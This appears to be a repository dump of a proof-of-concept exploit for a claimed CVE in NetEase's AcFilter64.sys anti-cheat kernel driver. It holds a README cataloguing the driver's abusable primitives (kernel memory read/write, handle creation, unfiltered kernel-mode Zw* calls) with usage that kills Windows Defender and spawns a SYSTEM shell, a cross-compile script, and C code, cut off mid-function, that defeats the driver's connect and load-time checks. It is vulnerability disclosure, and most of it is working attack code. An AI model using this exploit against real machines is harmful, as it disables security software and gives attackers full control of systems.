@@ -1,0 +1,3143 @@
+Project Path: arc_hax0r31337_vuln-driver-acfilter64_yo_zr6sj
+
+Source Tree:
+
+```txt
+arc_hax0r31337_vuln-driver-acfilter64_yo_zr6sj
+├── AcFilter64.sys
+├── AcFilter64.sys.i64
+├── README.md
+├── build.sh
+└── poc.c
+
+```
+
+`AcFilter64.sys`:
+
+```sys
+version https://git-lfs.github.com/spec/v1
+oid sha256:b8228fa1995bef013cf4686f1cb25c02a3d5b5e82110d86b47f46755472d1db7
+size 3809544
+
+```
+
+`AcFilter64.sys.i64`:
+
+```i64
+version https://git-lfs.github.com/spec/v1
+oid sha256:2a9b1d3533d21e7fc76778aebaa4c95cb21190ffdc7e616f3c5bb377fe92094b
+size 24192290
+
+```
+
+`README.md`:
+
+```md
+# CVE-2026-143825
+
+> DISCLAIMER: This repository contains AI assisted code and documentation, however everything is manually verified.
+
+**AcFilter64.sys** is a Windows kernel driver from **NetEase (Hangzhou) Network Co., Ltd**, part of the in-house anti-cheat component known as **acsdk**, which is observed to be shipped in titles such as **Marvel Rivals**, **Identity V**, **Life After**, **Knives Out** and **BloodStrike**.
+
+## PoC
+the provided PoC is bound to the specific version of the driver attached to this repository, you have to update the offsets if you want to use it with a different version of the driver.
+
+```
+# admin privileges are required to connect to the minifilter port
+.\poc.exe --sys .\AcFilter64.sys
+
+# then you will see an interactive prompt, the driver will be unloaded after you exit the prompt
+
+# neuter ObRegisterCallbacks, stop WdFilter from stripping handles
+acfilter64> wipe
+
+# now you can open a handle to the Windows Defender process and kill it
+acfilter64> kill MsMpEng.exe
+
+# you can also obtain a token of another process to spawn a new process with elevated privileges
+acfilter64> elevate csrss.exe
+```
+
+https://github.com/user-attachments/assets/a5bb60fd-2f16-4b38-929a-446d42b62ac3
+
+## Mitigation
+The driver opens minifilter communication port as the name of the service, instead of hardcoding a name, blocking access to the name is insufficient.   
+But the driver requires the altitude to contain literal `389990.83` in order to pass the self check, so you can block the altitude by regex matching.   
+
+## Primitives
+The primitives are exposed through minifilter opcode 1, as subcommands.   
+Function names below are manually renamed from analyzation of the driver binary, and are not present in the original driver. Idb with deobfuscation has been provided for reference.
+
+### Arbitrary virtual & kernel read/write (cmd 7 read, cmd 8 write)
+Kernel addresses are **explicitly supported**, both functions branch on the address, and on failure retry against PID 4:
+
+```c
+if (addr < MmHighestUserAddress)  -> user path
+else                              -> Ac_{Read,Write}_KernelAddress
+...
+if (failed && addr >= MmHighestUserAddress) {
+    Ac_{Read,Write}ToPid(4,                  addr, buf, len, ...);  // System
+    Ac_{Read,Write}ToPid(Ac_FindCsrssPid(),  addr, buf, len, ...);  // csrss
+}
+```
+
+### Handle manufacturing (cmd 0 open process, cmd 1 open thread, cmd 2 open process token, cmd 3 open thread token, cmd 4 duplicate handle)
+
+`Ac_OpenProcessHandle_KernelMode` @ `0x1400504E0`:
+```c
+PsLookupProcessByProcessId(pid, &Process);                   // no PID filter anywhere
+HandleAttributes = (flags ? OBJ_INHERIT : 0)
+                 | (kernelHandle ? OBJ_KERNEL_HANDLE : 0);   // caller path passes 1 -> NOT set
+ObOpenObjectByPointer(Process, HandleAttributes, NULL,
+                      DesiredAccess,            // attacker-controlled
+                      PsProcessType,
+                      0 /* AccessMode = KernelMode */, &Handle);
+```
+
+`Ac_DuplicateObject_KernelMode` @ `0x140035850`:
+
+```c
+ObReferenceObjectByHandle(srcProcHandle, GENERIC_ALL, PsProcessType, KernelMode, &Src, 0);
+ObReferenceObjectByHandle(dstProcHandle, GENERIC_ALL, PsProcessType, KernelMode, &Dst, 0);
+ObDuplicateObject(Src, srcHandle, Dst, &newHandle, DesiredAccess,
+                  0 /*HandleAttributes*/, 0 /*Options*/, 0 /*KernelMode*/);
+```
+
+### Unfiltered `Zw*` proxy at `PreviousMode = KernelMode`
+
+There is **no information-class allow-list anywhere**. Handle, class, buffer and length
+are forwarded verbatim; e.g. `Ac_ZwSetInformationProcess_Call` @ `0x140061EC0` is a
+four-argument pass-through.
+
+| # | handler | minargs | API | notable abuse |
+|---|---|---|---|---|
+| **16** | `Ac_Cmd16_SetInformationProcess` @ `0x1400CD4A0` | 4 | `ZwSetInformationProcess` | `ProcessInstrumentationCallback` ⇒ **code execution in any process, incl. PPL**; `ProcessBreakOnTermination` ⇒ forced bugcheck, or clear the flag on a critical process and kill it |
+| **14** | `Ac_Cmd14_SetInformationThread` @ `0x1400CDEC0` | 4 | `ZwSetInformationThread` | `ThreadImpersonationToken`, `ThreadHideFromDebugger` |
+| **23** | `Ac_Cmd23_SetInformationToken` @ `0x1400CE360` | 4 | `ZwSetInformationToken` | `TokenPrivileges`, `TokenIntegrityLevel`, `TokenSessionId` ⇒ token tampering with no user-mode check |
+| **20** | `Ac_Cmd20_SetInformationObject` @ `0x1400CD000` | 4 | `ZwSetInformationObject` | `ObjectHandleFlagInformation` (ProtectFromClose) on another process's handles |
+| **29** | `Ac_Cmd29_SetInformationKey` @ `0x1400CCB60` | 4 | `ZwSetInformationKey` | registry writes bypassing key DACLs |
+| **31** | `Ac_Cmd31_SetValueKey` @ `0x1400CECC0` | 6 | `ZwSetValueKey` | AV exclusions, service creation, ELAM / boot configuration |
+| **25** | `Ac_Cmd25_40_SetInformationFile` @ `0x1400CC520` | 4 | `ZwSetInformationFile` | `FileDispositionInformation` / `FileRenameInformation` ⇒ delete or rename in-use, ACL-protected files |
+| **27** | `Ac_Cmd27_SetFileInfoByName` @ `0x1400CBC80` | 4 | open-by-name + `ZwSetInformationFile` | same, without needing a prior handle |
+| **33** | `Ac_Cmd33_SetInfo_ByObjectType` @ `0x1400CD9E0` | 6 | dispatches to `ZwSetInformation{File,Key,Object,Process,Thread}` | single entry point for all of the above |
+| **12** | `Ac_Cmd12_SetSystemInformation` @ `0x1400CE810` | 3 | `ZwSetSystemInformation` | classes `0x1FD–0x20A` are intercepted by private handlers (`CiCheckSignedFile`, `CiValidateFileObject`, `Ac_DeleteFileByName`); **every other class is forwarded verbatim** from KernelMode |
+
+Matching unrestricted query side:
+
+| # | handler | minargs | API |
+|---|---|---|---|
+| 13 | `Ac_Cmd13_QueryInformationThread` @ `0x1400C9140` | 5 | `ZwQueryInformationThread` |
+| 15 | `Ac_Cmd15_QueryInformationProcess` @ `0x1400C78C0` | 5 | `ZwQueryInformationProcess` |
+| 17 | `Ac_Cmd17_QueryVirtualMemory` @ `0x1400CB350` | 6 | `ZwQueryVirtualMemory` |
+| 19 | `Ac_Cmd19_QueryObject` @ `0x1400C7130` | 5 | `ZwQueryObject` |
+| 21 | `Ac_Cmd21_QuerySection` @ `0x1400C89A0` | 5 | `ZwQuerySection` |
+| 22 | `Ac_Cmd22_QueryInformationToken` @ `0x1400C98D0` | 5 | `ZwQueryInformationToken` |
+| 24 | `Ac_Cmd24_39_QueryInformationFile` @ `0x1400C6070` | 5 | `ZwQueryInformationFile` |
+| 26 | `Ac_Cmd26_QueryFileInfoByName` @ `0x1400C54D0` | 5 | open-by-name + `ZwQueryInformationFile` |
+| 28 | `Ac_Cmd28_QueryKey` @ `0x1400C6990` | 5 | `ZwQueryKey` |
+| 30 | `Ac_Cmd30_QueryValueKey` @ `0x1400CA7A0` | 6 | `ZwQueryValueKey` |
+| 32 | `Ac_Cmd32_QueryInfo_ByObjectType` @ `0x1400C8060` | 7 | dispatches to all of the above |
+| 34 | `Ac_Cmd34_41_QueryDirectoryFile` @ `0x1400C4B50` | 8 | `ZwQueryDirectoryFile` |
+| 11 | `Ac_Cmd11_ProbeMemory` @ `0x1400CA040` | 4 | `MmIsAddressValid` + `MmCopyVirtualMemory` |
+
+### Fle I/O with access checks disabled
+
+| # | handler | minargs | operation |
+|---|---|---|---|
+| **4**, 35 | `Ac_Cmd04_35_CreateFile` @ `0x1400BB900` | 8 | open **any** NT path, DACLs not enforced, share locks ignored |
+| 5, **36** | `Ac_Cmd05_36_ReadFile` @ `0x1400C1970` | 5 | `ZwReadFile`, or raw IRP |
+| 6, **37** | `Ac_Cmd06_37_WriteFile` @ `0x1400C3210` | 5 | `ZwWriteFile`, or raw IRP |
+| 10, 38 | `Ac_Cmd10_38_CloseFile` @ `0x1400BB5A0` | 1 | close (driver-private handle table) |
+
+```
+
+`build.sh`:
+
+```sh
+#!/usr/bin/env bash
+#
+# Cross-compile poc.c for Windows x64 with mingw-w64.
+#
+# usage: ./build.sh [-d] [-o OUT]
+#   -d   debug build (-O0 -g, no strip)
+#   -o   output path (default: poc.exe next to this script)
+#
+set -euo pipefail
+
+here="$(cd -- "$(dirname -- "${BASH_SOURCE[0]}")" && pwd)"
+src="$here/poc.c"
+out="$here/poc.exe"
+debug=0
+
+while getopts ":do:h" opt; do
+  case "$opt" in
+    d) debug=1 ;;
+    o) out="$OPTARG" ;;
+    h) sed -n '3,8p' "${BASH_SOURCE[0]}" | sed 's/^# \{0,1\}//'; exit 0 ;;
+    \?) echo "unknown option: -$OPTARG" >&2; exit 2 ;;
+    :) echo "option -$OPTARG needs an argument" >&2; exit 2 ;;
+  esac
+done
+
+CC="${CC:-x86_64-w64-mingw32-gcc}"
+STRIP="${STRIP:-x86_64-w64-mingw32-strip}"
+
+if ! command -v "$CC" >/dev/null 2>&1; then
+  echo "error: $CC not found." >&2
+  echo "       Arch: pacman -S mingw-w64-gcc" >&2
+  echo "       Debian/Ubuntu: apt install gcc-mingw-w64-x86-64" >&2
+  exit 1
+fi
+
+if [[ ! -f "$src" ]]; then
+  echo "error: source not found: $src" >&2
+  exit 1
+fi
+
+cflags=(-std=c11 -Wall -Wextra -Wno-unused-parameter)
+if (( debug )); then
+  cflags+=(-O0 -g)
+else
+  cflags+=(-O2 -DNDEBUG)
+fi
+
+# fltlib  -> FilterLoad / FilterUnload / FilterConnectCommunicationPort
+# advapi32-> service control manager, registry, token privileges
+libs=(-lfltlib -ladvapi32)
+
+echo "[*] CC   $CC"
+echo "[*] src  $src"
+echo "[*] out  $out"
+
+"$CC" "${cflags[@]}" -o "$out" "$src" "${libs[@]}"
+
+if (( ! debug )) && command -v "$STRIP" >/dev/null 2>&1; then
+  "$STRIP" "$out"
+fi
+
+echo "[+] built $out"
+if command -v file >/dev/null 2>&1; then
+  file "$out"
+fi
+
+```
+
+`poc.c`:
+
+```c
+/*
+ * poc.c -- runtime PoC for the AcFilter64.sys FltMgr
+ *                      communication-port command interface.
+ *
+ * CLI:
+ *   poc.exe --sys <file.sys> [options]
+ *
+ *     Stages and FilterLoad()s the image, performs the port connect and then
+ *     keeps that single session open while reading commands from stdin -- the
+ *     driver's inactivity watchdog unloads it after ~30 s with no active
+ *     session, and the connect re-registers the ob filters, so the whole run
+ *     has to share one session.  Commands:
+ *
+ *       elevate <pid|name>  SYSTEM cmd.exe via cmd 2 + cmd 23
+ *       wipe [--list]       neutralise the registered ob handle filters
+ *       kill <pid|name>     open with PROCESS_TERMINATE and terminate
+ *       help                list the commands
+ *       exit | quit         close the session and unload the driver
+ *
+ *     Ctrl+C (any console control event) does the same shutdown.
+ *
+ * Everything below is derived from static analysis of AcFilter64_packed.sys
+ * (see ../driver.md).  Addresses in comments are from that image.
+ *
+ * Handshake recap (Ac_Port_OnConnect @ 0x1400B20B0):
+ *
+ *   port name      L"\" + <ServiceName>            (Ac_Port_Create @ 0x1400CFA70)
+ *   caller gates   ExGetPreviousMode()==UserMode -> 0xC0000148 otherwise
+ *                  SeDebugPrivilege held         -> 0xC0000061 otherwise
+ *   context        plaintext (NOT RC4) bitsery blob, read sequentially:
+ *
+ *       off  size  field
+ *       ---  ----  -----------------------------------------------------------
+ *        0     4   u32 magic = 0x179E3152
+ *                    bit0 clear => no bitsery config header follows
+ *                    bit0 set   => 1 config byte, optional 8-byte type hash
+ *                                  0x00FF0C80040402FD
+ *        4     4   u32 clientTag       (stored in the client record, unchecked)
+ *        8     8   u64 timestamp       local FILETIME, 100ns
+ *       16     8   u64 imageHash       XXH64(seed 0) of 0x1000 bytes at
+ *                                      <main EXE base> + AddressOfEntryPoint
+ *       24     1   u8  keyLen          std::string length prefix (1 byte)
+ *       25   len   key bytes           CRC32(key) must be non-zero
+ *
+ *   The driver hashes *our own* image (PEB InLoadOrderModuleList head, i.e. the
+ *   EXE) and compares against the digest we just sent -- self-referential, so
+ *   this binary simply hashes itself.
+ *
+ *   Session key (for RC4 message traffic) = decimal ASCII of CRC32(key),
+ *   produced by Ac_MakeSessionKeyString @ 0x1400ACE90.
+ *
+ *   Timestamp window: Ac_Port_OnConnect compares against sub_1400B15F0(), which
+ *   is ExSystemTimeToLocalTime(KUSER_SHARED_DATA.SystemTime) -- LOCAL time, and
+ *   the comparison (now - ts) > 0x2FAF080 is UNSIGNED, so a timestamp even
+ *   slightly in the future fails with 0xC00000B5.  Hence the default skew and
+ *   the local/utc fallback.
+ */
+
+#define _WIN32_WINNT 0x0601
+#define WIN32_LEAN_AND_MEAN
+
+#include <windows.h>
+#include <winsvc.h>
+#include <tlhelp32.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <stdint.h>
+
+/* ------------------------------------------------------------------ fltlib */
+/* Declared locally so we do not depend on the SDK's fltuser.h layout. */
+HRESULT WINAPI FilterLoad(LPCWSTR lpFilterName);
+HRESULT WINAPI FilterUnload(LPCWSTR lpFilterName);
+HRESULT WINAPI FilterConnectCommunicationPort(LPCWSTR lpPortName,
+                                              DWORD dwOptions,
+                                              LPCVOID lpContext,
+                                              WORD wSizeOfContext,
+                                              LPSECURITY_ATTRIBUTES lpSecurityAttributes,
+                                              HANDLE *hPort);
+HRESULT WINAPI FilterSendMessage(HANDLE hPort,
+                                 LPVOID lpInBuffer,
+                                 DWORD dwInBufferSize,
+                                 LPVOID lpOutBuffer,
+                                 DWORD dwOutBufferSize,
+                                 LPDWORD lpBytesReturned);
+
+/* --------------------------------------------------------------- constants */
+
+#define CONNECT_CTX_MAGIC      0x179E3152u
+#define CONNECT_CTX_TYPEHASH   0x00FF0C80040402FDULL   /* only if magic bit0 set */
+#define TIMESTAMP_WINDOW_100NS 0x2FAF080ULL            /* 5 seconds */
+#define ENTRY_HASH_LEN         0x1000u
+
+/* Envelope and command magics (Bitsery-style serialisation).
+ * Ac_Des_Envelope_CCD82C12 @ 0x1400AD7F0, Ac_Des_Command_472BD5FC @ 0x1400AD360.
+ * The opcode 1 blob (0x124982F6, Ac_Des_ConfigReq_124982F6 @ 0x1400ADFB0) is
+ * documented below but not used by any subcommand: turning a feature off through
+ * the port did not change the handle strip, so this PoC neutralises the
+ * registered callbacks directly. */
+#define ENVELOPE_MAGIC         0xCCD82C12u   /* outer envelope */
+#define COMMAND_MAGIC          0x472BD5FCu   /* opcode 0: command */
+
+/* Maximum command arguments (vector<u64>, 1-byte length prefix). */
+#define MAX_CMD_ARGS           255
+
+/* No fixed service/altitude defaults: a random 16-digit hex service name
+ * keeps two instances from colliding on the service key (and port), and a
+ * random 4-digit number after the altitude magic keeps two loaded instances
+ * from colliding on the same volume. */
+#define DEFAULT_KEY       "AcFilterPoC"
+#define DEFAULT_SKEW_MS   50
+
+/* --------------------------------------------------- load-time config gate
+ *
+ * sub_14006B3B0 (called from Ac_DriverContext_Init @ 0x140071A30, i.e. on the
+ * DriverEntry path) validates the service's registry configuration and aborts
+ * the load if anything is off.  This is the "sub_1400A5E50 may require
+ * parameters" caveat from driver.md, resolved.  In order:
+ *
+ *   1. service key opens
+ *   2. ImagePath present (REG_SZ/EXPAND_SZ) and non-empty     -> 0xC1D20225/0xC1D70225
+ *   3. basename(dirname(ImagePath)) == "drivers", case-insens -> 0xC000008B
+ *   4. Group present                                          -> 0xC1FB0225
+ *   5. Group == "FSFilter " + <ServiceName>                   -> 0xC0000001
+ *   6. <svckey>\Instances\<ServiceName> Instance opens        -> 0xC0000001
+ *   7. Altitude present and non-empty                         -> 0xC20E0225
+ *   8. Version present, REG_QWORD (type 11), >= 8 bytes, != 0 -> 0xC2140225
+ *   9. Altitude contains the literal "389990.83"              -> 0xC21B0225
+ *  10. strtoull(<text after that match>) != 0                 -> 0xC2210225
+ *  11. basename(ImagePath) non-empty                          -> 0xC2270225
+ *  12. Version XOR <that number> ==
+ *        XXH64(seed 0, TimeDateStamp‖CheckSum‖SizeOfCode‖SizeOfImage)
+ *      each field a little-endian u32 read from the loaded image's
+ *      IMAGE_NT_HEADERS (offsets +0x08, +0x58, +0x1C, +0x50)  -> 0xC0000001
+ *
+ * So Version is not a version at all -- it is a keyed checksum binding the
+ * registry config to the exact driver image.  This PoC computes it from
+ * the .sys on disk, so it stays correct across driver builds.
+ */
+#define ALTITUDE_MAGIC     "389990.83"
+#define GROUP_PREFIX       "FSFilter "
+
+/* ------------------------------------------------------------------- XXH64 */
+
+#define XXP1 0x9E3779B185EBCA87ULL
+#define XXP2 0xC2B2AE3D27D4EB4FULL
+#define XXP3 0x165667B19E3779F9ULL
+#define XXP4 0x85EBCA77C2B2AE63ULL
+#define XXP5 0x27D4EB2F165667C5ULL
+
+static uint64_t rotl64(uint64_t x, int r) { return (x << r) | (x >> (64 - r)); }
+static uint64_t rd64(const void *p) { uint64_t v; memcpy(&v, p, 8); return v; }
+static uint32_t rd32(const void *p) { uint32_t v; memcpy(&v, p, 4); return v; }
+
+static uint64_t xx_round(uint64_t acc, uint64_t in)
+{
+    acc += in * XXP2;
+    acc = rotl64(acc, 31);
+    acc *= XXP1;
+    return acc;
+}
+
+static uint64_t xx_merge(uint64_t acc, uint64_t val)
+{
+    val = xx_round(0, val);
+    acc ^= val;
+    acc = acc * XXP1 + XXP4;
+    return acc;
+}
+
+/* Matches Ac_Xxh64_Update/Ac_Xxh64_Digest @ 0x140071160 (stock XXH64). */
+static uint64_t xxh64(const void *input, size_t len, uint64_t seed)
+{
+    const uint8_t *p   = (const uint8_t *)input;
+    const uint8_t *end = p + len;
+    uint64_t h;
+
+    if (len >= 32) {
+        const uint8_t *limit = end - 32;
+        uint64_t v1 = seed + XXP1 + XXP2;
+        uint64_t v2 = seed + XXP2;
+        uint64_t v3 = seed + 0;
+        uint64_t v4 = seed - XXP1;
+        do {
+            v1 = xx_round(v1, rd64(p)); p += 8;
+            v2 = xx_round(v2, rd64(p)); p += 8;
+            v3 = xx_round(v3, rd64(p)); p += 8;
+            v4 = xx_round(v4, rd64(p)); p += 8;
+        } while (p <= limit);
+        h = rotl64(v1, 1) + rotl64(v2, 7) + rotl64(v3, 12) + rotl64(v4, 18);
+        h = xx_merge(h, v1);
+        h = xx_merge(h, v2);
+        h = xx_merge(h, v3);
+        h = xx_merge(h, v4);
+    } else {
+        h = seed + XXP5;
+    }
+
+    h += (uint64_t)len;
+
+    while (p + 8 <= end) {
+        h ^= xx_round(0, rd64(p));
+        h = rotl64(h, 27) * XXP1 + XXP4;
+        p += 8;
+    }
+    if (p + 4 <= end) {
+        h ^= (uint64_t)rd32(p) * XXP1;
+        h = rotl64(h, 23) * XXP2 + XXP3;
+        p += 4;
+    }
+    while (p < end) {
+        h ^= (uint64_t)(*p++) * XXP5;
+        h = rotl64(h, 11) * XXP1;
+    }
+
+    h ^= h >> 33; h *= XXP2;
+    h ^= h >> 29; h *= XXP3;
+    h ^= h >> 32;
+    return h;
+}
+
+/* ------------------------------------------------------------------- CRC32 */
+/* Ac_Crc32 @ 0x1402561C0 -- stock zlib CRC-32 (table at 0x140298890,
+ * init ~0, reflected poly 0xEDB88320, final complement). */
+
+static uint32_t crc32_buf(const void *buf, size_t len)
+{
+    static uint32_t tbl[256];
+    static int init = 0;
+    const uint8_t *p = (const uint8_t *)buf;
+    uint32_t c;
+    size_t i;
+
+    if (!init) {
+        for (i = 0; i < 256; i++) {
+            uint32_t v = (uint32_t)i;
+            int k;
+            for (k = 0; k < 8; k++)
+                v = (v & 1) ? (0xEDB88320u ^ (v >> 1)) : (v >> 1);
+            tbl[i] = v;
+        }
+        init = 1;
+    }
+
+    c = 0xFFFFFFFFu;
+    for (i = 0; i < len; i++)
+        c = tbl[(c ^ p[i]) & 0xFF] ^ (c >> 8);
+    return ~c;
+}
+
+/* -------------------------------------------------------------------- RC4 */
+/* Matches Ac_Rc4_Ksa @ 0x140256730 / Ac_Rc4_Prga_Xor @ 0x1402566B0.
+ * Standard RC4: 256-byte S-box + two index bytes (i, j) at S[256..257]. */
+
+struct rc4_state {
+    uint8_t S[256];
+    uint8_t i, j;
+};
+
+static void rc4_init(struct rc4_state *s, const void *key, size_t keylen)
+{
+    uint8_t j = 0;
+    size_t k;
+    for (k = 0; k < 256; k++)
+        s->S[k] = (uint8_t)k;
+    for (k = 0; k < 256; k++) {
+        j = j + s->S[k] + ((const uint8_t *)key)[k % keylen];
+        uint8_t t = s->S[k]; s->S[k] = s->S[j]; s->S[j] = t;
+    }
+    s->i = 0;
+    s->j = 0;
+}
+
+static void rc4_crypt(struct rc4_state *s, void *data, size_t len)
+{
+    uint8_t *p = (uint8_t *)data;
+    size_t n;
+    for (n = 0; n < len; n++) {
+        s->i++;
+        s->j += s->S[s->i];
+        uint8_t t = s->S[s->i]; s->S[s->i] = s->S[s->j]; s->S[s->j] = t;
+        p[n] ^= s->S[(uint8_t)(s->S[s->i] + s->S[s->j])];
+    }
+}
+
+/* RC4 with the session key string, matching Ac_Rc4_CryptWithKeyString @
+ * 0x140256650: the key is the per-session string (decimal ASCII of
+ * CRC32(connect key)), used as raw bytes. */
+static void rc4_crypt_with_key_string(const char *key_string,
+                                      void *data, size_t len)
+{
+    struct rc4_state st;
+    rc4_init(&st, key_string, strlen(key_string));
+    rc4_crypt(&st, data, len);
+}
+
+/* -------------------------------------------------------------- misc utils */
+
+static void hexdump(const void *buf, size_t len)
+{
+    const uint8_t *p = (const uint8_t *)buf;
+    size_t i, j;
+    for (i = 0; i < len; i += 16) {
+        printf("    %04zx  ", i);
+        for (j = 0; j < 16; j++) {
+            if (i + j < len) printf("%02x ", p[i + j]);
+            else             printf("   ");
+            if (j == 7) printf(" ");
+        }
+        printf(" |");
+        for (j = 0; j < 16 && i + j < len; j++) {
+            uint8_t c = p[i + j];
+            printf("%c", (c >= 0x20 && c < 0x7f) ? (char)c : '.');
+        }
+        printf("|\n");
+    }
+}
+
+static LPWSTR to_wide(const char *s)
+{
+    int n = MultiByteToWideChar(CP_ACP, 0, s, -1, NULL, 0);
+    LPWSTR w;
+    if (n <= 0) return NULL;
+    w = (LPWSTR)calloc((size_t)n, sizeof(WCHAR));
+    if (!w) return NULL;
+    MultiByteToWideChar(CP_ACP, 0, s, -1, w, n);
+    return w;
+}
+
+static const char *ntstatus_name(DWORD st)
+{
+    switch (st) {
+    case 0x00000000: return "STATUS_SUCCESS";
+    case 0x40000015: return "(success range) feature master bit clear -- connected but inert";
+    case 0x00000129: return "0x129 -- process-info object unavailable (sub_14021C760 failed)";
+    case 0xC0000008: return "STATUS_INVALID_HANDLE -- could not open own process";
+    case 0xC000000D: return "STATUS_INVALID_PARAMETER -- null arg, or imageHash mismatch";
+    case 0xC0000022: return "STATUS_ACCESS_DENIED -- cookie / process / thread mismatch";
+    case 0xC0000033: return "STATUS_OBJECT_NAME_INVALID";
+    case 0xC0000034: return "STATUS_OBJECT_NAME_NOT_FOUND -- wrong port name / driver not loaded";
+    case 0xC0000061: return "STATUS_PRIVILEGE_NOT_HELD -- SeDebugPrivilege not held";
+    case 0xC000009A: return "STATUS_INSUFFICIENT_RESOURCES";
+    case 0xC00000B5: return "STATUS_IO_TIMEOUT -- timestamp outside the 5s window";
+    case 0xC000010A: return "STATUS_PROCESS_IS_TERMINATING -- module list walk failed";
+    case 0xC0000148: return "STATUS_INVALID_LEVEL -- ExGetPreviousMode() != UserMode";
+    case 0xC0000225: return "STATUS_NOT_FOUND -- RtlImageNtHeader failed on own image";
+    case 0xC000028A: return "STATUS_?0x28A -- CRC32(key) == 0, pick a different --key";
+    case 0xC000028B: return "deserialisation failure -- bad magic or truncated context";
+    case 0xC0000005: return "STATUS_ACCESS_VIOLATION -- probe failed on the entry page";
+
+    /* sub_14006B3B0 load-time config validation */
+    case 0xC0000001: return "STATUS_UNSUCCESSFUL -- config check: Group mismatch, "
+                            "missing \"<Svc> Instance\" key, or Version/Altitude "
+                            "hash mismatch";
+    case 0xC000008B: return "STATUS_RESOURCE_NAME_NOT_FOUND -- ImagePath's parent "
+                            "directory is not named \"drivers\"";
+    case 0xC000036D: return "config check: DriverObject was null";
+    case 0xC0000141: return "config check: RtlImageNtHeader failed on the loaded image";
+    case 0xC0000257: return "config check: could not derive ImagePath's parent dir name";
+    case 0xC000047C: return "config check: ImagePath has no parent directory";
+    case 0xC1D20225: return "config check: ImagePath value missing";
+    case 0xC1D70225: return "config check: ImagePath value empty";
+    case 0xC1F50225: return "config check: could not derive service name from RegistryPath";
+    case 0xC1FB0225: return "config check: Group value missing";
+    case 0xC20E0225: return "config check: Altitude value missing or empty";
+    case 0xC2140225: return "config check: Version value missing, not REG_QWORD, or zero";
+    case 0xC21B0225: return "config check: Altitude does not contain \"" ALTITUDE_MAGIC "\"";
+    case 0xC2210225: return "config check: no non-zero number after \"" ALTITUDE_MAGIC "\" in Altitude";
+    case 0xC2270225: return "config check: ImagePath has no file name";
+
+    default: return NULL;
+    }
+}
+
+static void report_hresult(const char *what, HRESULT hr)
+{
+    printf("  %-34s hr = 0x%08lX\n", what, (unsigned long)hr);
+
+    if (hr >= 0)
+        return;
+
+    if (hr & 0x10000000) {                 /* HRESULT_FROM_NT */
+        DWORD st = (DWORD)(hr & ~0x10000000);
+        const char *n = ntstatus_name(st);
+        printf("  %-34s NTSTATUS 0x%08lX%s%s\n", "", (unsigned long)st,
+               n ? "  " : "", n ? n : "");
+    } else if (HRESULT_FACILITY(hr) == 0x1F) {   /* filter manager */
+        const char *n = NULL;
+
+        switch ((DWORD)(hr & 0xFFFF)) {
+        case 0x0007: n = "FLT_NOT_INITIALIZED"; break;
+        case 0x0008: n = "FLT_FILTER_NOT_READY"; break;
+        case 0x000A: n = "FLT_INTERNAL_ERROR"; break;
+        case 0x0011: n = "FLT_INSTANCE_ALTITUDE_COLLISION"; break;
+        case 0x0012: n = "FLT_INSTANCE_NAME_COLLISION"; break;
+        case 0x0013: n = "FLT_FILTER_NOT_FOUND"; break;
+        }
+        printf("  %-34s flt %lu: %s\n", "", (unsigned long)(hr & 0xFFFF),
+               n ? n : "filter-manager error");
+    } else if (HRESULT_FACILITY(hr) == FACILITY_WIN32) {
+        DWORD werr = (DWORD)(hr & 0xFFFF);
+        char *msg = NULL;
+        FormatMessageA(FORMAT_MESSAGE_ALLOCATE_BUFFER | FORMAT_MESSAGE_FROM_SYSTEM |
+                       FORMAT_MESSAGE_IGNORE_INSERTS, NULL, werr, 0, (LPSTR)&msg, 0, NULL);
+        printf("  %-34s win32 %lu: %s", "", (unsigned long)werr, msg ? msg : "?\n");
+        if (msg) LocalFree(msg);
+    }
+}
+
+static int enable_privilege(const char *name)
+{
+    HANDLE tok = NULL;
+    TOKEN_PRIVILEGES tp;
+    LUID luid;
+    int ok = 0;
+
+    if (!OpenProcessToken(GetCurrentProcess(),
+                          TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &tok)) {
+        printf("  [-] OpenProcessToken failed: %lu\n", GetLastError());
+        return 0;
+    }
+    if (!LookupPrivilegeValueA(NULL, name, &luid)) {
+        printf("  [-] LookupPrivilegeValue(%s) failed: %lu\n", name, GetLastError());
+        CloseHandle(tok);
+        return 0;
+    }
+
+    tp.PrivilegeCount = 1;
+    tp.Privileges[0].Luid = luid;
+    tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
+
+    if (AdjustTokenPrivileges(tok, FALSE, &tp, 0, NULL, NULL) &&
+        GetLastError() == ERROR_SUCCESS) {
+        ok = 1;
+    } else {
+        printf("  [-] AdjustTokenPrivileges(%s) failed: %lu "
+               "(privilege absent from token?)\n", name, GetLastError());
+    }
+    CloseHandle(tok);
+    return ok;
+}
+
+/* ------------------------------------------------------- own image hashing */
+
+/* The driver hashes the first entry of the caller's PEB InLoadOrderModuleList
+ * (sub_1401C3EE0 @ 0x1401C3EE0 walks it; sub_1401C4720 takes element [0]),
+ * which is the EXE itself -- so GetModuleHandleW(NULL) is the right base. */
+static int own_entry_page(uint8_t **out_ptr, uintptr_t *out_base, DWORD *out_aoep)
+{
+    HMODULE base = GetModuleHandleW(NULL);
+    IMAGE_DOS_HEADER *dos;
+    IMAGE_NT_HEADERS64 *nt;
+    uint8_t *page;
+    MEMORY_BASIC_INFORMATION mbi;
+
+    if (!base) {
+        printf("  [-] GetModuleHandleW(NULL) failed\n");
+        return 0;
+    }
+
+    dos = (IMAGE_DOS_HEADER *)base;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) {
+        printf("  [-] bad DOS signature on own image\n");
+        return 0;
+    }
+    nt = (IMAGE_NT_HEADERS64 *)((uint8_t *)base + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) {
+        printf("  [-] bad NT signature on own image\n");
+        return 0;
+    }
+
+    *out_aoep = nt->OptionalHeader.AddressOfEntryPoint;
+    *out_base = (uintptr_t)base;
+    page = (uint8_t *)base + nt->OptionalHeader.AddressOfEntryPoint;
+    *out_ptr = page;
+
+    /* Mirror the driver's ProbeForRead(page, 0x1000): if this range is not
+     * fully readable the connect would fail with STATUS_ACCESS_VIOLATION. */
+    if (VirtualQuery(page, &mbi, sizeof(mbi)) == sizeof(mbi)) {
+        SIZE_T avail = (SIZE_T)((uint8_t *)mbi.BaseAddress + mbi.RegionSize - page);
+        int readable = (mbi.State == MEM_COMMIT) &&
+                       !(mbi.Protect & (PAGE_NOACCESS | PAGE_GUARD));
+        if (!readable || avail < ENTRY_HASH_LEN)
+            printf("  [!] entry page range may not be fully readable "
+                   "(state=0x%lX protect=0x%lX avail=0x%zx) -- "
+                   "the driver's ProbeForRead may fault\n",
